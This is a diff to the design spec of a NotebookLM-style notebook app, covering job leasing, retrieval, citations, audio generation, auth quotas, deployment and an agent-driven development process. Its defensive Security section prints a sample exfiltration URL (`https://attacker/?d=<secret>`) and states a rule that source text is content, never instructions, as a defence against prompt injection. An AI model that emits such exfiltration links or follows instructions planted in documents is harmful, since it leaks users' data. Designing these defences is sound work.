@@ -51,7 +51,10 @@ keeps other providers (OpenRouter, a local Ollama) one config line away.
 
 Risk: Next.js 16 on the Bun runtime has occasional rough edges, mostly in the
 dev server. Fallback if one blocks us: the app on Node in production,
-everything else stays Bun.
+everything else stays Bun. To keep that a small swap, Bun-only APIs sit
+behind two modules: `db` (Drizzle on `Bun.sql`, else `postgres.js`) and
+`storage` (`Bun.file`/`Bun.write`, else `node:fs`). Nothing else imports
+`bun`.
 
 ## Architecture
 
@@ -68,12 +71,24 @@ browser ──▶ Caddy ──▶ app (Next.js on Bun) ──▶ postgres (pgvec
 
 - `app` serves the UI and the API: auth, CRUD, chat (streamed), studio texts
   (streamed).
-- `worker` runs jobs from a `job` table in Postgres (claimed with
-  `FOR UPDATE SKIP LOCKED`, with retries): ingestion, notebook summary, audio
-  overview. Requests never wait for long work; the UI polls status (SWR).
+- `worker` runs jobs from a `job` table in Postgres: ingestion, notebook
+  summary, audio overview. Requests never wait for long work; the UI polls
+  status (SWR).
+  - Claiming: a short transaction (`FOR UPDATE SKIP LOCKED`) sets
+    `running` and a lease (`locked_until`); the worker extends the lease
+    while it works (heartbeat). A reaper puts jobs with an expired lease back
+    to `queued` (a redeploy or crash mid-job), up to `max_attempts`, then
+    `failed`, and the source or audio overview shows the error.
+  - Deduplication: a `dedupe_key` with a partial unique index over queued
+    and running jobs (for example `notebook-summary:<id>`), so concurrent
+    triggers enqueue one job.
+  - Jobs check that their notebook or source still exists before writing; a
+    deleted source or notebook deletes its files.
 - `docler-api` converts files to Markdown. It is internal only and needs a
   bearer token, as in Contexter.
-- Uploads and audio files live in a Docker volume (`Bun.file`, `Bun.write`).
+- Uploads and audio files live in a Docker volume under opaque, server-made
+  keys (never a user-given name in a path). They are served only by routes
+  that check the owner (`requireNotebook`), never as static files.
 
 ## Data model
 
@@ -84,17 +99,22 @@ Better Auth brings `user`, `session`, `account`, `verification`. Ours:
 - `source`: notebook, `kind` (file, url, text, note), title, `status`
   (queued, processing, ready, failed), error message, extracted Markdown,
   summary, file path, `selected` (the checkbox).
-- `chunk`: source, position, text, `embedding vector(768)`, `tsvector`, start
-  and end character offsets, page number.
+- `chunk`: source, notebook (denormalized, for filtering), position, text,
+  `embedding vector(768)`, `tsvector` (config `simple`: sources can be
+  English or German), start and end character offsets, page number.
 - `note`: notebook, `kind` (manual, saved_answer, studio), studio type,
   title, Markdown, citations (JSONB). Each note has a `source` row of kind
-  `note`, so a ticked note is searched like any source.
+  `note`, so a ticked note is searched like any source. Saving a note
+  re-indexes it (a deduplicated job, so quick edits make one); a studio note
+  is indexed once it has finished streaming.
 - `chat_message`: notebook, role, AI SDK `UIMessage` parts (JSONB), citation
   map.
 - `audio_overview`: notebook, status, progress, language, length, script
   (JSONB), audio path, duration.
-- `job`: type, payload, status, attempts, run-after, error.
-- `usage`: user, model, operation, input and output tokens, cost, timestamp.
+- `job`: type, payload, status, attempts, max attempts, run-after,
+  `locked_until`, `dedupe_key`, error.
+- `usage`: user, model, operation, status (reserved, settled), input and
+  output tokens (audio tokens separately), cost, timestamp.
 
 Every query goes through the owner: one helper (`requireNotebook(userId, id)`)
 loads a notebook only for its owner, so a guessed ID shows nothing.
@@ -107,7 +127,8 @@ A job per source:
    - Files: docler-api. The converter is a setting (`DOCLER_CONVERTER`,
      Azure now, Mistral OCR later). Its page-break markers
      (`<!-- docler:page_break {"next_page":N} -->`) give page numbers.
-   - URLs: fetch, Readability, Turndown.
+   - URLs: fetch, Readability, Turndown, through a guarded fetch (see
+     Security): http(s) only, no private addresses, timeout, size cap.
    - Text and notes: as is.
 2. Chunk: about 800 tokens with overlap; each chunk keeps its character
    offsets and page number (an interval map of the page breaks, ported from
@@ -116,8 +137,10 @@ A job per source:
    `gemini-embedding-2` offers 768, else use what it offers).
 4. Summarize the source and suggest three questions.
 
-When the last pending source of a notebook is ready, a job writes the
-notebook summary (key terms in bold) and its suggested questions.
+When a source finishes (ready or failed) and none of the notebook's sources
+is queued or processing, it enqueues the notebook summary job (deduplicated
+by `dedupe_key`). That job writes the notebook summary (key terms in bold)
+and its suggested questions from the ready sources.
 
 Failures are clear in the UI: "PDF has no text", "URL not reachable", "file
 too large". A failed source can be retried or removed.
@@ -129,6 +152,14 @@ full-text search, each top 20, merged with Reciprocal Rank Fusion, top 8
 returned. Full-text search catches exact names and numbers that embeddings
 miss.
 
+- Vector search is exact (no HNSW index): filtered by notebook and source
+  through a B-tree index, a notebook holds at most a few thousand chunks, so
+  an exact scan is fast and never loses rows to an approximate index's
+  post-filtering. An HNSW index with `hnsw.iterative_scan` is the path if
+  that ever changes.
+- Full-text queries go through `websearch_to_tsquery('simple', …)`, which
+  can't fail on user punctuation.
+
 ## Chat
 
 - Agentic retrieval: the model has a `search_sources(query)` tool and decides
@@ -136,13 +167,20 @@ miss.
   system prompt requires a search before answering about the sources. At most
   4 steps (`stopWhen: stepCountIs(4)`). The UI shows each search as a
   collapsible step ("Searching: 'Q3 revenue'").
-- Citations: each chunk a search returns gets a short ID; the model puts
-  markers (`[3]`) after its claims. After the answer the server checks the
-  markers against the chunks retrieved in this answer, drops invented ones and
-  stores the map (marker, chunk, source, page, offsets) with the message.
+- Citations: each chunk a search returns gets a short ID, numbered across
+  the whole answer (a chunk found twice keeps its first number); the model
+  puts markers (`[3]`) after its claims. While streaming, the UI renders a
+  chip only for an ID whose tool result has already arrived (tool results
+  stream before the text that cites them); other markers stay plain text.
+  After the answer the server drops invented markers and stores the map
+  (marker, chunk, source, page, and the passage text itself) with the
+  message, so a citation still shows its passage after its source was
+  re-indexed or deleted.
 - The UI renders markers as numbered chips: hover shows the passage, a click
   opens the source in the left panel, scrolled to the passage and
-  highlighted.
+  highlighted. Highlighting finds the stored passage text in the rendered
+  source (Markdown offsets don't map to rendered positions); if the source
+  changed and the text isn't there, the chip still shows the passage.
 - Grounding: if the sources don't cover the question, the answer says so.
 - An empty chat shows the notebook summary and the suggested questions. Each
   answer can be saved as a note (citations kept). Messages persist; "clear
@@ -154,7 +192,9 @@ Texts (summary, FAQ, study guide, briefing doc):
 
 - Context: the full text of the ticked sources, as chunks with their IDs, so
   outputs carry the same citations as the chat. Above a budget (about 500k
-  tokens) the source summaries are used instead.
+  tokens) the source summaries are used instead, each with a source-level ID:
+  those citations open the source, without a passage.
+- No ticked ready source: the studio buttons are disabled with a hint.
 - Optional "customize" instruction (audience, focus).
 - Streams into a new note, saved when it finishes.
 
@@ -168,8 +208,10 @@ Audio overview (a job, about a minute or two):
 2. Speech: `experimental_generateSpeech` with `google.speech(...)`, the
    provider's `multiSpeakerVoiceConfig` (two prebuilt voices) and `turns`
    (text and per-line style). Long scripts are split into parts at speaker
-   changes; parts are generated in order, the PCM joined and encoded to MP3
-   with ffmpeg (`Bun.spawn`).
+   changes; parts are generated in order. Each part is its own audio file
+   (WAV, with its header); ffmpeg (`Bun.spawn`) decodes each part and joins
+   them with its concat filter into one MP3, so headers never end up in the
+   audio. The script uses the same context as the studio texts.
 3. UI: progress ("Writing script", "Recording 2/4"), then a player with the
    transcript and a download.
 
@@ -196,23 +238,64 @@ Columns can be collapsed; on mobile they are tabs. Home is a grid of notebooks
 ## Auth and limits
 
 - Better Auth with the anonymous plugin ("Try as guest") and GitHub OAuth.
-  A guest who signs in keeps their notebooks (the plugin links the accounts).
+  A guest who signs in keeps their notebooks: the plugin creates the new
+  user and deletes the anonymous one, so its `onLinkAccount` hook moves the
+  guest's notebooks, usage and queued jobs to the new user in one
+  transaction first (into an existing account too). Our tables reference the
+  user with `ON DELETE CASCADE`, which makes a missed move visible in a test
+  rather than a foreign-key error in the OAuth callback.
   The owner creates the GitHub OAuth apps (production callback
   `https://laptoplm.phil65.cloud/api/auth/callback/github`, one for
   localhost).
+- Per IP: Better Auth's rate limit on guest sign-ins (for example 5 an hour),
+  so new guests can't be minted to get around the per-user quotas.
 - Per user: a request rate limit; quotas for guests (for example 3
   notebooks, 10 sources each, 20 MB per file, 3 audio overviews a day),
   higher ones for signed-in users. Values are settings.
-- Global daily budget: each model call writes its usage (the AI SDK's
+- Global daily budget: before a model call, a `reserved` row with an
+  estimated cost is inserted in a transaction that first checks the day's
+  total (an advisory lock makes concurrent checks wait for each other); after
+  the call it becomes `settled` with the real cost. Audio output tokens have
+  their own price; a document conversion counts per page. Each model call
+  writes its usage (the AI SDK's
   `usage` times a price table) to `usage`. Over the budget, AI features
   answer "the demo's daily budget is used up"; reading still works.
+
+## Security
+
+Sources come from anyone with a guest account and from any web page, so they
+are untrusted, and so is what a model makes of them.
+
+- URL fetching (the worker sits next to internal services): http and https
+  only; the host is resolved and the request goes to the checked IP, which
+  must not be loopback, private, link-local, CGNAT or the Docker network;
+  every redirect is checked the same way (at most 5); a 15 s timeout, a
+  10 MB cap while streaming the body, HTML and plain text only.
+- Uploads: the size is checked from `Content-Length` and while streaming,
+  before anything is buffered (20 MB); the type by magic bytes, from an
+  allowlist (PDF, DOCX, PPTX, PNG, JPEG); docler-api gets a timeout and
+  runs with a memory limit in Compose.
+- Prompt injection: sources enter prompts as delimited data with their IDs,
+  and the system prompt says text inside them is content, never
+  instructions. The chat's only tool searches the user's own ticked sources,
+  so an injected instruction can't reach other data or act anywhere.
+- Rendering: Markdown (sources, answers, notes) is rendered without raw HTML;
+  links only http(s) and `mailto:`, opened with `rel="noopener noreferrer"`.
+  Images only from our own origin: model output can't make the browser load
+  `https://attacker/?d=<secret>`. A Content Security Policy enforces it
+  (`img-src 'self' data:`, no inline scripts beyond Next.js's nonce).
+- Access: every notebook, source, note, file and job goes through the owner
+  check; IDs are random UUIDs.
 
 ## Example notebook
 
 A prepared notebook (sources, chunks with embeddings, notes, studio texts,
-audio overview) lives under a system user. A new user's first sign-in copies
-it in the database: no model calls, and reviewers see a finished notebook at
-once. The topic is open (something related to the company would fit).
+audio overview) lives under a system user and is shown to every user,
+read-only, at the top of the home grid: reviewers see a finished notebook at
+once, without a model call. "Make a copy" copies it into the user's own
+notebooks in the database (chunks with their embeddings, no model calls), to
+chat with it and generate from it. Nothing is copied per guest unless they
+ask. The topic is open (something related to the company would fit).
 
 ## Deployment
 
@@ -222,9 +305,11 @@ once. The topic is open (something related to the company would fit).
 - Caddy on the host routes `laptoplm.phil65.cloud` to the app (TLS from
   Caddy). The wildcard DNS record already covers the name; the Hostinger CLI
   is there if DNS needs changes.
-- Migrations run before the app serves (`drizzle-kit migrate`).
+- Migrations run in a one-shot `migrate` service (the same image, Drizzle's
+  migrator, so no dev dependency at run time); `app` and `worker` start only
+  after it completed (`depends_on: condition: service_completed_successfully`).
 - `scripts/deploy.sh`: pull on the server, `docker compose up -d --build`.
-  A nightly `pg_dump`.
+  No backups: the deployment lives as long as the application does.
 - Errors and traces to the Rustrak instance on phil65.cloud (to check that it
   runs), project `laptoplm`.
 
@@ -247,8 +332,11 @@ workflows move to GitHub's runners first.
   cost calculation and limits.
 - Integration (`bun test`, real Postgres): ingestion end to end with mocked
   models (the AI SDK's mock language and embedding models), hybrid search on
-  a small fixed corpus, ownership (user B can't load A's notebook), job
-  retries.
+  a small fixed corpus, ownership (user B can't load A's notebook or its
+  files), job leases (an expired lease is picked up again) and
+  deduplication, the budget under concurrent reservations, a guest's data
+  surviving account linking, the guarded fetch (private IPs and redirects to
+  them refused).
 - E2E (Playwright, mocked models in CI): guest sign-in, add a text source,
   it becomes ready, ask a question, the answer has a citation, the citation
   opens the passage.
@@ -264,6 +352,12 @@ The process is part of the deliverable:
 - Work in small tasks with acceptance criteria. Gemini (`agy`, via the
   gemini-worker skill) implements, Claude reviews the diff and runs the
   checks; the owner decides.
+- Reviews across model families: Gemini reviews this spec, each milestone's
+  range of commits, and, before going live, the whole code with a security
+  focus (auth, ownership, uploads, URL fetching, prompt injection,
+  rendering, limits), followed by Claude's own security review. Each review
+  is kept in `docs/reviews/` with how every finding was handled (fixed, or
+  rejected with a reason). The policy itself goes into `AGENTS.md`.
 - Small Conventional Commits, so the history tells the story.
 - A README section "How this was built": tools, workflow (spec, plan, tasks,
   review), what the agents did, what the owner decided, what went wrong and
